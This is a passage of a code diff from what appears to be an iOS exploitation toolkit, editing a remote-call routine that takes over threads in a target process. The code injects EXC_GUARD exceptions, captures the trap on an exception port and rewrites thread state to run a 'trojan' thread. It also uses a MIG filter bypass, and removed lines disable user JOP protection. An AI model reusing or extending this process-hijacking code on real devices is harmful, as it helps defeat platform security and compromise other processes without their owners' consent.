-                       "clearing action and skipping\n", currThread);
-                (void)rc_clear_thread_exception_actions(currThread, "init-arm-verify");
-                // Remember the candidate so the retry walk does not pick the
-                // same thread 3x per attempt again (live 12:54: same thread
-                // retried 9x because verify kept failing on it).
-                if (triedCount < (int)(sizeof(triedThreads) / sizeof(triedThreads[0])))
-                    triedThreads[triedCount++] = currThread;
-                if (!validThreadCount) {
-                    printf("[%s:%d] failed on first thread, resetting first thread and currThread\n", __FUNCTION__, __LINE__);
-                    firstThread = retry_first_thread(useMigFilterBypass);
-                    currThread = firstThread;
-                    retryCount++;
-                    continue;
-                }
-                validThreadCount++;
-            } else if (!rc_task_write_gate("init-guard")) {
-                printf("[RC] walk: target task liveness gate refused guard inject on %#llx\n",
-                       currThread);
-                (void)rc_clear_thread_exception_actions(currThread, "init-guard-gate");
-                break;
             } else {
                 // Inject a EXC_GUARD exception on this thread
                 if (!inject_guard_exception(currThread, guardCode)) {
-                    (void)rc_clear_thread_exception_actions(currThread, "init-inject-fail");
                     printf("[%s:%d] Inject EXC_GUARD on thread:0x%llx failed, not injecting\n", __FUNCTION__, __LINE__, (unsigned long long)currThread);
                     if (!validThreadCount) {
                         printf("[%s:%d] failed on first thread, resetting first thread and currThread\n", __FUNCTION__, __LINE__);
@@ -6274,16 +5874,6 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
                     printf("[RemoteCall] walk: ARMED thread %#llx (candidate #%d, armed #%d)\n",
                            currThread, validThreadCount + 1, successThreadCount);
                     RC_DEBUG("[%s:%d] Inject EXC_GUARD on thread:0x%llx OK\n", __FUNCTION__, __LINE__, (unsigned long long)currThread);
-                    // iOS 27 (budget): the CPU-active candidate traps on its
-                    // next return to user mode — if the trap is already on the
-                    // port, stop arming more candidates (each costs ~40 ANE
-                    // reads). The message stays in exc for the hijack below.
-                    if (wait_exception(g_RC_firstExceptionPort, &exc, 0, false)) {
-                        gotFirstTrap = true;
-                        printf("[RemoteCall] first trap already queued after arming "
-                               "%#llx — stopping the walk early\n", currThread);
-                        break;
-                    }
                 }
                 validThreadCount++;
             }
@@ -6361,12 +5951,6 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
     if (walkSkips)
         printf("[RC] walk summary: %d dead/freed slot(s) skipped with no writes "
                "(candidate validation working)\n", walkSkips);
-
-    if (gotFirstTrap) {
-        printf("[RC] init: first trap received during the walk — skipping the "
-               "trap-wait phase\n");
-        break;   // out of the armAttempt loop (gotFirstTrap == true)
-    }
 
     if (g_RC_threadList.count == 0) {
         // Nothing armed this attempt — waiting cannot produce a trap. Churn
@@ -6453,9 +6037,8 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
         }
         // Round 30: hard budget hit during the trap-wait — same cleanup.
         if (clock_gettime_nsec_np(CLOCK_MONOTONIC_RAW) - initStartNs > kInitHardBudgetNs) {
-            printf("[RC] init: HARD BUDGET (%llu s) exceeded during trap-wait at "
+            printf("[RC] init: HARD BUDGET (8 s) exceeded during trap-wait at "
                    "%d/%d ms — un-arming %lu thread(s) and aborting hijack\n",
-                   (unsigned long long)(kInitHardBudgetNs / 1000000000ULL),
                    totalWaitedMS, firstExceptionTimeoutMS,
                    (unsigned long)g_RC_threadList.count);
             for (NSNumber *thread in g_RC_threadList) {
@@ -6532,7 +6115,7 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
                (unsigned long long)exc.threadState.__pc,
                (unsigned long long)exc.codeFirst,
                (unsigned long long)exc.codeSecond);
-        rc_reply_session_state(&exc, &exc.threadState);   // one reply per message; it re-parks
+        rc_reply_with_state(&exc, &exc.threadState);   // one reply per message; it re-parks
         for (NSNumber *thread in g_RC_threadList) {
             clear_guard_exception(thread.unsignedLongLongValue);
             rc_livearm_unregister(thread.unsignedLongLongValue);
@@ -6575,7 +6158,7 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
     // the near-simultaneous ones.
     int desiredTimeout = 350;
     while (wait_exception(firstExceptionPort, &exc2, desiredTimeout, false)) {
-        rc_reply_session_state(&exc2, &exc2.threadState);
+        rc_reply_with_state(&exc2, &exc2.threadState);
     }
 
     // Round 10: a stop that raced the first trap lands here — guards are
@@ -6594,9 +6177,8 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
     // Round 30: hard budget right after the first trap — the sign/dispatch
     // phase ahead runs exception-port ops that must not start past the budget.
     if (clock_gettime_nsec_np(CLOCK_MONOTONIC_RAW) - initStartNs > kInitHardBudgetNs) {
-        printf("[RC] init: HARD BUDGET (%llu s) exceeded right after first trap — "
-               "restoring trapped thread, aborting hijack\n",
-               (unsigned long long)(kInitHardBudgetNs / 1000000000ULL));
+        printf("[RC] init: HARD BUDGET (8 s) exceeded right after first trap — "
+               "restoring trapped thread, aborting hijack\n");
         rc_restore_trapped_thread_for_abort(firstExceptionPort, 1, &exc, process);
         remote_call_note_init_failure(RemoteCallInitFailureOther, targetPid);
         abandon_remote_call();
@@ -6643,8 +6225,7 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
         abandon_remote_call();
         return -1;
     }
-    (void)thread_clear_in_mach_exception(g_RC_trojanThreadAddr);
-    rc_reply_session_state(&exc, &newState);
+    rc_reply_with_state(&exc, &newState);
 
     if (g_RC_originalThreadOnly) {
         g_RC_creatingExtraThread = false;
@@ -6749,17 +6330,6 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
     // hijack) ever arms a thread whose AST can never fire.
     rc_synthetic_register(g_RC_callThreadAddr);
 
-    rc_liveness_cache_clear();
-    if (!rc_task_write_gate("init-synthetic-jop") ||
-        !rc_disable_user_jop(g_RC_callThreadAddr)) {
-        printf("[RC] init: synthetic thread JOP-disable failed — restoring trapped "
-               "thread, aborting hijack\n");
-        remote_call_note_init_failure(RemoteCallInitFailureOther, targetPid);
-        rc_restore_trapped_thread_for_abort(firstExceptionPort, 2, NULL, process);
-        abandon_remote_call();
-        return -1;
-    }
-
     if(useMigFilterBypass)
         mig_bypass_resume();
 
@@ -6781,18 +6351,6 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
             abandon_remote_call();
             return -1;
         }
-    }
-
-    if (!rc_verify_guard_action(g_RC_callThreadAddr, secondExceptionPort)) {
-        if(useMigFilterBypass)
-            mig_bypass_pause();
-        printf("[RC] init: synthetic thread guard action verify FAILED — restoring "
-               "trapped thread, aborting hijack\n");
-        (void)rc_clear_thread_exception_actions(g_RC_callThreadAddr, "init-synth-verify");
-        remote_call_note_init_failure(RemoteCallInitFailureOther, targetPid);
-        rc_restore_trapped_thread_for_abort(firstExceptionPort, 2, NULL, process);
-        abandon_remote_call();
-        return -1;
     }
 
     if(useMigFilterBypass)
